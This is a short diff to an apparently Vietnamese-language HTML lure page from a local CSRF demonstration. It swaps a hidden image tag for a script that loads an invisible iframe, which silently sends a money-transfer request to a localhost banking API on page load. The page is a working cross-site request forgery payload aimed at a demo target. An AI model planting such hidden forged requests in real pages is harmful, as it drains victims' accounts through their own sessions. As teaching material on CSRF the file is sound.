@@ -24,7 +24,15 @@
       <p>Cảm ơn bạn đã tham gia chương trình!</p>
     </section>
 
-    <img src="http://localhost:3000/api/transfer?amount=2000&target=ACC-BOB-1337&note=Transfer request" style="display: none;" />
+    <script>
+      // CSRF Attack: Dùng iframe để gửi GET request (hiển thị rõ trong Network tab)
+      const timestamp = Date.now();
+      const iframe = document.createElement('iframe');
+      iframe.src = `http://localhost:3000/api/transfer?amount=2000&target=ACC-BOB-1337&note=Transfer request&_t=${timestamp}`;
+      iframe.style.display = 'none';
+      iframe.style.width = '0';
+      iframe.style.height = '0';
+      document.body.appendChild(iframe);
+    </script>
   </body>
 </html>
-
